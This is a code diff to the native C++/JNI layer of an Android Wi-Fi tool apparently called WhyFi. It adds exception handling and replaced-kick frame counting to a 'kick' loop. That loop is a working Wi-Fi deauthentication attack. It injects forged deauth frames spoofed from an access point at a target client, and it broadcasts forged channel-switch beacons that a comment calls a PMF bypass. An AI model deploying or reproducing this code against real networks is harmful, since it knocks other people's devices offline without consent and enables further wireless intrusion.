@@ -126,6 +126,11 @@ std::atomic<int> g_kick_channel{0};
 std::atomic<bool> g_kick_active{false};
 std::atomic<int> g_kick_loop_frames{0};
 std::thread g_kick_thread;
+// Frames of the kick a new kickStart replaced (read once by the service's
+// kickReplaced after a successful start): the loop's counter above is
+// restarted from zero at the same moment, so this is the only surviving
+// copy for the replaced kick's kick_stop event. 0 = nothing was replaced.
+std::atomic<int> g_kick_replaced_frames{0};
 // Serializes spawn/join of g_kick_thread between kickStart, kickStop and
 // the capture teardown: concurrent calls would otherwise race on the
 // std::thread object itself. The loop thread never takes this mutex, and
@@ -783,41 +788,48 @@ void kickLoop(const uint8_t *ap, const uint8_t *client, int mode, int annCh, int
     const bool wantCsa = mode != 0;      // 1 = CSA, 2 = both
     while (g_kick_active.load() && !g_stop.load() && g_running.load()) {
         int sent = 0;
-        {
-            std::lock_guard<std::mutex> kl(g_kick_mu);
-            if (g_tx_armed.load() && g_radio) {
-                const int hold = g_kick_channel.load();
-                const int cur = static_cast<int>(g_stats[CURRENT_CHANNEL].load());
-                if (hold == 0 || cur == hold) {
-                    const std::vector<uint8_t> &rt = (cur >= 1 && cur <= 14) ? g_rt_24 : g_rt_5;
-                    if (wantDeauth) {
-                        for (int i = 0; i < 4; i++) {
-                            std::vector<uint8_t> f =
-                                devourer::sta::mgmt_hdr(devourer::sta::kFcDeauth, client, ap, ap);
-                            devourer::sta::put_le16(f, 7);
-                            devourer::sta::assign_seq(f, g_kick_seq++);
-                            if (!kickSend(f.data(), f.size(), rt)) break;  // adapter gone; next tick re-checks
-                            sent++;
+        // Any exception acts like a send failure: break, don't let it escape
+        // the thread function (that would std::terminate the whole process).
+        try {
+            {
+                std::lock_guard<std::mutex> kl(g_kick_mu);
+                if (g_tx_armed.load() && g_radio) {
+                    const int hold = g_kick_channel.load();
+                    const int cur = static_cast<int>(g_stats[CURRENT_CHANNEL].load());
+                    if (hold == 0 || cur == hold) {
+                        const std::vector<uint8_t> &rt = (cur >= 1 && cur <= 14) ? g_rt_24 : g_rt_5;
+                        if (wantDeauth) {
+                            for (int i = 0; i < 4; i++) {
+                                std::vector<uint8_t> f =
+                                    devourer::sta::mgmt_hdr(devourer::sta::kFcDeauth, client, ap, ap);
+                                devourer::sta::put_le16(f, 7);
+                                devourer::sta::assign_seq(f, g_kick_seq++);
+                                if (!kickSend(f.data(), f.size(), rt)) break;  // adapter gone; next tick re-checks
+                                sent++;
+                            }
                         }
-                    }
-                    if (wantCsa) {
-                        // AngryOxide PMF bypass: beacons are broadcast and
-                        // carry no MME, so clients cannot filter them.
-                        for (int count = 5; count >= 1; count--) {
-                            std::vector<uint8_t> f =
-                                whyfi::buildCsaBeacon(ap, ssid, annCh, newCh, count);
-                            if (f.empty()) break;  // SSID refused — the train is aborted
-                            devourer::sta::assign_seq(f, g_kick_seq++);
-                            if (!kickSend(f.data(), f.size(), rt)) break;
-                            sent++;
+                        if (wantCsa) {
+                            // AngryOxide PMF bypass: beacons are broadcast and
+                            // carry no MME, so clients cannot filter them.
+                            for (int count = 5; count >= 1; count--) {
+                                std::vector<uint8_t> f =
+                                    whyfi::buildCsaBeacon(ap, ssid, annCh, newCh, count);
+                                if (f.empty()) break;  // SSID refused — the train is aborted
+                                devourer::sta::assign_seq(f, g_kick_seq++);
+                                if (!kickSend(f.data(), f.size(), rt)) break;
+                                sent++;
+                            }
                         }
                     }
                 }
             }
-        }
-        if (sent > 0) {
-            g_kick_loop_frames += sent;
-            g_stats[KICK_FRAMES] += sent;
+            if (sent > 0) {
+                g_kick_loop_frames += sent;
+                g_stats[KICK_FRAMES] += sent;
+            }
+        } catch (...) {
+            trace("kick: tick threw, stopping the loop");
+            break;
         }
         std::this_thread::sleep_for(std::chrono::milliseconds(250));
     }
@@ -1304,7 +1316,10 @@ Java_com_whyfi_app_usbmon_UsbMonitorNative_kickStart(JNIEnv *env, jobject, jstri
     // concurrent stop cannot land between the two.
     {
         std::lock_guard<std::mutex> tl(g_kick_thread_mu);
-        stopKickLoopLocked();
+        // A replaced kick's total survives only here (see the global above):
+        // captured before the counter restarts, read once by kickReplaced.
+        if (stopKickLoopLocked())
+            g_kick_replaced_frames = g_kick_loop_frames.load();
         g_kick_loop_frames = 0;  // fresh count, like kickStop's exchange
         g_kick_channel = hold;
         g_kick_active = true;
@@ -1337,6 +1352,14 @@ Java_com_whyfi_app_usbmon_UsbMonitorNative_kickStop(JNIEnv *, jobject) {
     }
     if (wasActive) trace("kick: stopped after " + std::to_string(frames) + " frames");
     return frames;
+}
+
+// ⚡ Frames the kick a new kickStart replaced had sent (see the global
+// above): consumed once by the service after a successful start, for the
+// replaced kick's kick_stop event — 0 = nothing was replaced.
+extern "C" JNIEXPORT jint JNICALL
+Java_com_whyfi_app_usbmon_UsbMonitorNative_kickReplaced(JNIEnv *, jobject) {
+    return g_kick_replaced_frames.exchange(0);
 }
 
 // Hunt target as "aa:bb:cc:dd:ee:ff" (empty ends the hunt) and the channel
